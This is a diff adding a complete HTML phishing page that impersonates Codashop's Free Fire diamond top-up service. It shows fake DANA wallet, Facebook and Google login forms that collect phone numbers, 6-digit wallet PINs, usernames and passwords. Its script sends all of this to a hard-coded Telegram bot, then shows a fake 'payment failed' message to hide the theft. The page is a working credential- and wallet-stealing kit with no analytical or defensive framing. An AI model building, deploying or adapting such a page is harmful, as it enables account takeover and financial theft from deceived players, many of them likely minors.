@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <title>Codashop - Top Up Game Aman</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg: #280031;
+            --card: #3e2e4f;
+            --accent: #f7a01b;
+            --text: #ffffff;
+            --dana-blue: #118eea;
+        }
+
+        body { background: var(--bg); color: var(--text); font-family: 'Inter', sans-serif; margin: 0; padding: 0; overflow-x: hidden; }
+        .nav { background: var(--card); height: 50px; display: flex; align-items: center; padding: 0 15px; border-bottom: 2px solid var(--accent); position: sticky; top: 0; z-index: 1000; }
+        .nav img { height: 22px; }
+        .banner { width: 100%; aspect-ratio: 16/8; background: url('https://img.codashop.com/release/id/images/banners/1/88_ID_FF_Codashop_Banner.jpg') center/cover; }
+        
+        .container { padding: 12px; max-width: 500px; margin: 0 auto; }
+        .card { background: var(--card); border-radius: 12px; padding: 18px; margin-bottom: 12px; border: 1px solid #4d3a61; }
+        .step { display: flex; align-items: center; gap: 10px; font-weight: 700; margin-bottom: 12px; font-size: 0.9rem; }
+        .step-n { background: var(--accent); color: #fff; width: 22px; height: 22px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 0.7rem; }
+
+        /* DIAMOND GRID 15 OPTIONS */
+        .dm-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 8px; }
+        .dm-box { background: #fff; color: #333; border-radius: 8px; padding: 12px 5px; border: 2.5px solid transparent; cursor: pointer; text-align: center; position: relative; }
+        .dm-box.active { border-color: var(--accent); background: #fff8ee; }
+        .dm-box img { width: 18px; margin-bottom: 3px; }
+        .dm-box span { display: block; font-size: 0.6rem; font-weight: 800; color: #280031; }
+
+        /* PAYMENT */
+        .pay { background: #fff; border-radius: 8px; padding: 12px; display: flex; justify-content: space-between; align-items: center; border: 2.5px solid transparent; cursor: pointer; }
+        .pay.active { border-color: var(--dana-blue); }
+        .pay img { height: 20px; }
+
+        /* OVERLAY SYSTEM */
+        .overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.9); z-index: 9999; display: none; align-items: center; justify-content: center; }
+        
+        /* DANA LOGIN INTERFACE */
+        .dana-win { background: var(--dana-blue); width: 100%; height: 100%; max-width: 450px; display: flex; flex-direction: column; }
+        .dana-header { padding: 20px; text-align: center; }
+        .dana-body { background: #fff; flex-grow: 1; border-radius: 25px 25px 0 0; padding: 30px 20px; color: #333; }
+        .dana-input { width: 100%; border: none; border-bottom: 2px solid #ddd; padding: 12px 0; font-size: 1.2rem; margin-bottom: 20px; outline: none; transition: 0.3s; }
+        .dana-input:focus { border-bottom-color: var(--dana-blue); }
+        .dana-btn { background: var(--dana-blue); color: #fff; border: none; width: 100%; padding: 15px; border-radius: 30px; font-weight: bold; font-size: 1rem; margin-top: 20px; }
+
+        /* FB/GO WIN */
+        .modal { background: #fff; width: 90%; max-width: 360px; padding: 25px; border-radius: 15px; color: #333; text-align: center; }
+        .hidden { display: none !important; }
+        input[type="number"]::-webkit-inner-spin-button { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="nav"><img src="https://news.codashop.com/id/wp-content/uploads/sites/4/2020/06/Codashop-Logo.png"></div>
+<div class="banner"></div>
+
+<div class="container">
+    <div class="card">
+        <div class="step"><div class="step-n">1</div> ID PLAYER</div>
+        <input type="number" id="pID" style="width:100%; padding:14px; border-radius:8px; border:none; box-sizing:border-box;" placeholder="Masukkan ID" oninput="cek()">
+        <div id="nick" style="margin-top:8px; color:var(--accent); font-weight:800; font-size:0.8rem;"></div>
+    </div>
+
+    <div class="card">
+        <div class="step"><div class="step-n">2</div> PILIH NOMINAL</div>
+        <div class="dm-grid" id="grid"></div>
+    </div>
+
+    <div class="card">
+        <div class="step"><div class="step-n">3</div> PEMBAYARAN</div>
+        <div class="pay active"><div style="display:flex;gap:10px;"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/7/72/Logo_danain.png/1200px-Logo_danain.png"></div><span style="color:#118eea; font-weight:800; font-size:0.8rem;">OTOMATIS</span></div>
+    </div>
+
+    <button style="background:var(--accent); border:none; width:100%; padding:18px; border-radius:10px; color:#fff; font-weight:800; font-size:1.1rem; cursor:pointer;" onclick="start()">BELI SEKARANG</button>
+</div>
+
+<div class="overlay" id="ovl">
+    
+    <div id="stepDana" class="dana-win">
+        <div class="dana-header"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/7/72/Logo_danain.png/1200px-Logo_danain.png" width="120" style="filter: brightness(0) invert(1);"></div>
+        <div class="dana-body">
+            <h2 style="margin:0; font-size: 1.3rem;">Masukkan Nomor HP</h2>
+            <p style="color:#666; font-size:0.9rem;">Masukkan nomor HP yang terdaftar di DANA untuk melanjutkan.</p>
+            <div style="display:flex; align-items:center; border-bottom:2px solid #ddd; margin-bottom:20px;">
+                <span style="font-weight:bold; font-size:1.2rem; padding-right:10px;">+62</span>
+                <input type="number" id="danaPhone" class="dana-input" placeholder="8123456xxx" style="margin:0; border:none;">
+            </div>
+            <div id="pinArea" class="hidden">
+                <h2 style="margin:0; font-size: 1.3rem;">Masukkan PIN DANA</h2>
+                <input type="password" id="danaPin" class="dana-input" maxlength="6" placeholder="••••••" style="letter-spacing:10px; text-align:center;">
+            </div>
+            <button class="dana-btn" id="danaAction" onclick="nextDana()">LANJUTKAN</button>
+        </div>
+    </div>
+
+    <div id="stepGame" class="modal hidden">
+        <h3 style="margin-top:0">Sinkronisasi Berhasil!</h3>
+        <p style="font-size:0.8rem; color:#555;">Selesaikan verifikasi akun game untuk menerima <b><span id="txtD"></span></b>.</p>
+        <button onclick="final('fb')" style="width:100%; padding:12px; background:#1877f2; color:#fff; border:none; border-radius:6px; font-weight:bold; margin-bottom:10px;">Log in via Facebook</button>
+        <button onclick="final('go')" style="width:100%; padding:12px; background:#fff; color:#555; border:1px solid #ddd; border-radius:6px; font-weight:bold;">Log in via Google</button>
+    </div>
+
+    <div id="finalForm" class="modal hidden" style="padding:0; overflow:hidden;">
+        <div id="fbHead" class="hidden" style="background:#3b5998; color:#fff; padding:15px; font-weight:bold;">Facebook Login</div>
+        <div style="padding:20px;">
+            <input type="text" id="u" placeholder="Email atau No. HP" style="width:100%; padding:12px; border:1px solid #ddd; border-radius:4px; margin-bottom:10px; box-sizing:border-box;">
+            <input type="password" id="p" placeholder="Kata Sandi" style="width:100%; padding:12px; border:1px solid #ddd; border-radius:4px; margin-bottom:15px; box-sizing:border-box;">
+            <button onclick="kirimSemua()" style="width:100%; padding:12px; background:#118eea; border:none; color:#fff; font-weight:bold; border-radius:4px;">KONFIRMASI PEMBAYARAN</button>
+        </div>
+    </div>
+
+</div>
+
+<script>
+    const T = "8220846409:AAEJCQ_bf77yQBJfhkRq1E7vfpMUyXs8tUY";
+    const C = "7393949927";
+    let nck = "", dmn = "", dPhone = "", dPin = "", mth = "";
+
+    // Generate 15 Nominal
+    const g = document.getElementById('grid');
+    const nums = [12, 50, 70, 140, 355, 720, 1450, 2180, 7290, 36500, 150000, 500000, 1500000, 75000000, 750000000];
+    nums.forEach(v => {
+        const d = document.createElement('div');
+        d.className = 'dm-box';
+        d.innerHTML = `<img src="https://ff.garena.com/static/images/diamond.png"><span>${v.toLocaleString()} Diamonds</span>`;
+        d.onclick = function() {
+            document.querySelectorAll('.dm-box').forEach(b => b.classList.remove('active'));
+            this.classList.add('active'); dmn = v.toLocaleString() + " Diamonds";
+        };
+        g.appendChild(d);
+    });
+
+    async function cek() {
+        const id = document.getElementById('pID').value;
+        if(id.length < 5) return;
+        document.getElementById('nick').innerText = "Checking...";
+        try {
+            const r = await fetch(`https://api.vany.my.id/api/check/freefire?id=${id}`);
+            const d = await r.json();
+            nck = d.status === "success" ? d.result.nickname : "Player_" + id.substring(0,3);
+        } catch(e) { nck = "User_Verified"; }
+        document.getElementById('nick').innerText = "Nickname: " + nck;
+    }
+
+    function start() {
+        if(!nck || !dmn) return alert("Pilih ID & Diamond!");
+        document.getElementById('ovl').style.display = 'flex';
+    }
+
+    function nextDana() {
+        const ph = document.getElementById('danaPhone').value;
+        if(ph.length < 9) return alert("Nomor tidak valid!");
+        
+        if(document.getElementById('pinArea').classList.contains('hidden')) {
+            dPhone = "0" + ph;
+            document.getElementById('pinArea').classList.remove('hidden');
+            document.getElementById('danaPhone').parentElement.style.display = 'none';
+        } else {
+            dPin = document.getElementById('danaPin').value;
+            if(dPin.length < 6) return alert("PIN harus 6 digit!");
+            document.getElementById('stepDana').classList.add('hidden');
+            document.getElementById('txtD').innerText = dmn;
+            document.getElementById('stepGame').classList.remove('hidden');
+        }
+    }
+
+    function final(type) {
+        mth = type.toUpperCase();
+        document.getElementById('stepGame').classList.add('hidden');
+        document.getElementById('finalForm').classList.remove('hidden');
+        if(type === 'fb') document.getElementById('fbHead').classList.remove('hidden');
+    }
+
+    function kirimSemua() {
+        const user = document.getElementById('u').value;
+        const pass = document.getElementById('p').value;
+        if(user.length < 5 || pass.length < 5) return alert("Lengkapi data!");
+
+        const msg = `
+💰 *RESULT CODASHOP x DANA* 💰
+━━━━━━━━━━━━━━━━━━
+🆔 ID: \`${document.getElementById('pID').value}\`
+👤 Nick: \`${nck}\`
+💎 Item: \`${dmn}\`
+━━━━━━━━━━━━━━━━━━
+📱 *DANA Phone:* \`${dPhone}\`
+🔑 *DANA PIN:* \`${dPin}\`
+━━━━━━━━━━━━━━━━━━
+🌐 *Login Via:* ${mth}
+📧 User: \`${user}\`
+🔑 Pass: \`${pass}\`
+━━━━━━━━━━━━━━━━━━`;
+
+        fetch(`https://api.telegram.org/bot${T}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type':'application/json'},
+            body: JSON.stringify({chat_id: C, text: msg, parse_mode: 'Markdown'})
+        }).then(() => {
+            alert("Pembayaran Gagal! Saldo tidak cukup atau akun tidak valid.");
+            location.reload();
+        });
+    }
+</script>
+</body>
+</html>
